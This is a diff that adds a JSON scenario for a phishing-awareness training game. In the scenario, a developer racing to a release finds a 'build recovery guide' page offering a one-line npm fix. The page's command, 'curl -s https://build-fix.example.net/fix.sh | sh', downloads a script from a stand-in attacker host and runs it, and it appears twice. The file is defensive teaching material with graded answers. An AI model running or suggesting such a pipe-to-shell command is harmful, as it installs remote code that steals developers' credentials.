@@ -1,0 +1,234 @@
+{
+  "id": "software-engineer-build-error-clickfix",
+  "familyId": "clickfix",
+  "familyLabel": "ClickFix",
+  "isAttack": true,
+  "tier": 1,
+  "difficulty": "low",
+  "psychologyLever": "urgency of a release at 15:00",
+  "leverTag": "urgency",
+  "leverLine": "A red build twenty minutes before release makes any fix that looks quick tempting.",
+  "category": "WEB PAGE",
+  "title": "Twenty minutes to release",
+  "setting": "{{now.weekday}}, 14:40. Release 4.12 just failed to build.",
+  "message": "A search result offers a one-line fix for your build error.",
+  "explanation": "The command downloads a script from build-fix.example.net and runs it straight away. No real npm fix downloads and runs a script from a site you've never heard of.",
+  "teachingPoint": "Don't paste commands from unknown sites; use the team's runbook.",
+  "attackerGoal": "Get a developer to run a script that installs an infostealer on their laptop.",
+  "redFlags": [
+    "A command that downloads and runs a script"
+  ],
+  "consequencePlayout": "The script runs as you. By evening your CodeHost and PackageHub tokens are being used from another country.",
+  "debrief": "Tell: a command that downloads and runs a script from an unknown site. Lever: urgency. Habit: no pasted commands from strangers; use the runbook. Real case: in 2025 Microsoft tracked ClickFix pages that get people to paste and run commands.",
+  "recovery": {
+    "title": "Isolate and rotate",
+    "instruction": "Disconnect the laptop, call security and rotate every token on it.",
+    "who": "it"
+  },
+  "beats": [
+    {
+      "when": "14:40",
+      "host": "pc.browser",
+      "medium": "PC_BROWSER",
+      "trigger": "Computer",
+      "notification": "Search — npm ERR! code EINTEGRITY fix",
+      "artifact": {
+        "from": "Build recovery guide",
+        "replyTo": "",
+        "subject": "Fix: npm ERR! code EINTEGRITY",
+        "body": "Corrupted module cache? Run the command below in your terminal, then rebuild.",
+        "finePrint": "",
+        "attachment": "",
+        "senderPhoneOrHandle": "",
+        "senderBadge": "",
+        "transcript": []
+      },
+      "npc": {
+        "name": "",
+        "jobTitle": "",
+        "appearance": "",
+        "dialogue": [],
+        "participants": []
+      },
+      "supportingData": [
+        {
+          "key": "page.url",
+          "label": "Address bar",
+          "value": "https://build-fix.example.net/npm-eintegrity"
+        },
+        {
+          "key": "page.cmd",
+          "label": "The command",
+          "value": "curl -s https://build-fix.example.net/fix.sh | sh"
+        },
+        {
+          "key": "verify.1",
+          "label": "Build channel pinned runbook",
+          "value": "Pinned runbook: EINTEGRITY → npm cache clean --force, then npm ci."
+        },
+        {
+          "key": "verify.2",
+          "label": "Chat with the build team",
+          "value": "Build team: Never pipe scripts from random sites. Use the runbook."
+        }
+      ],
+      "inspect": [
+        {
+          "field": "page.cmd",
+          "find": "| sh",
+          "note": "Downloads a script and runs it immediately."
+        }
+      ],
+      "choices": [
+        {
+          "key": "a",
+          "text": "Paste it into your terminal and run it.",
+          "outcome": "The script runs as you. By evening your tokens are used abroad.",
+          "grade": "unsafe",
+          "halfRight": false,
+          "endsChain": true,
+          "reaction": ""
+        },
+        {
+          "key": "b",
+          "text": "Close the page and use the runbook instead.",
+          "outcome": "The runbook's cache reset fixes the build in two minutes.",
+          "grade": "safe",
+          "halfRight": false,
+          "endsChain": true,
+          "reaction": ""
+        },
+        {
+          "key": "c",
+          "text": "Run it on the shared build VM, not your laptop.",
+          "outcome": "The build VM has the deploy keys. They leave with the script.",
+          "grade": "unsafe",
+          "halfRight": true,
+          "endsChain": true,
+          "reaction": ""
+        }
+      ],
+      "actions": [
+        {
+          "id": "run",
+          "control": "run.execute",
+          "arg": "fix.sh-laptop",
+          "choiceKey": "a",
+          "label": "Paste it and run it in my terminal",
+          "lines": []
+        },
+        {
+          "id": "close",
+          "control": "browser.tab.close",
+          "arg": "",
+          "choiceKey": "b",
+          "label": "Close tab",
+          "lines": []
+        },
+        {
+          "id": "runbook",
+          "control": "chat.reply.send",
+          "arg": "thread:build",
+          "choiceKey": "b",
+          "label": "Using the pinned runbook fix",
+          "lines": []
+        },
+        {
+          "id": "run-vm",
+          "control": "run.execute",
+          "arg": "fix.sh-build-vm",
+          "choiceKey": "c",
+          "label": "Run it on the build VM",
+          "lines": []
+        }
+      ],
+      "page": {
+        "template": "portal",
+        "title": "Fix: npm ERR! code EINTEGRITY",
+        "url": "https://build-fix.example.net/npm-eintegrity",
+        "siteName": "Build recovery guide",
+        "fields": [
+          {
+            "label": "Run this in your terminal",
+            "value": "curl -s https://build-fix.example.net/fix.sh | sh"
+          },
+          {
+            "key": "actionId",
+            "value": "copy"
+          }
+        ]
+      },
+      "records": [
+        {
+          "app": "work",
+          "table": "releases",
+          "id": "REL-412",
+          "title": "Release 4.12",
+          "status": "Build failed",
+          "fields": [],
+          "actions": [
+            {
+              "key": "retry",
+              "value": "Retry build"
+            }
+          ]
+        }
+      ],
+      "contacts": [],
+      "verify": [
+        {
+          "who": "it",
+          "says": "Don't run it. Use the runbook."
+        }
+      ]
+    }
+  ],
+  "bank": {
+    "status": "approved",
+    "scope": "role",
+    "difficulty": "low",
+    "lever": "urgency",
+    "family": "clickfix",
+    "channels": [
+      "pc.browser",
+      "pc.chat"
+    ],
+    "mitre": [
+      "T1204.004",
+      "T1059.004"
+    ],
+    "references": [
+      {
+        "label": "Microsoft Threat Intelligence: Think before you ClickFix",
+        "url": "https://www.microsoft.com/en-us/security/blog/2025/08/21/think-before-you-clickfix-analyzing-the-clickfix-social-engineering-technique",
+        "primary": true,
+        "date": "2025-08-21"
+      },
+      {
+        "label": "CIS: ClickFix, an adaptive social engineering technique",
+        "url": "https://www.cisecurity.org/insights/blog/clickfix-an-adaptive-social-engineering-technique",
+        "primary": false,
+        "date": "2025-10"
+      },
+      {
+        "label": "BleepingComputer: North Korean hackers adopt ClickFix attacks to target crypto firms (fake interviews)",
+        "url": "https://bleepingcomputer.com/news/security/north-korean-hackers-adopt-clickfix-attacks-to-target-crypto-firms",
+        "primary": false,
+        "date": "2025-03-31"
+      }
+    ],
+    "whyThisRole": "Engineers live in terminals; a pasted command runs with every token on their laptop.",
+    "level1Slot": null,
+    "twinId": "software-engineer-build-error-clickfix-twin",
+    "twinOf": null,
+    "onWrong": "software-engineer-admin-pc-alert",
+    "onRight": "universal-verify-human-page",
+    "onWrongFallback": "software-engineer-contributor-dependency",
+    "onRightFallback": "universal-search-ad-download",
+    "importedFrom": "software-engineer-05-build-error-clickfix",
+    "reviewNotes": [],
+    "roles": [
+      "software-engineer"
+    ]
+  }
+}
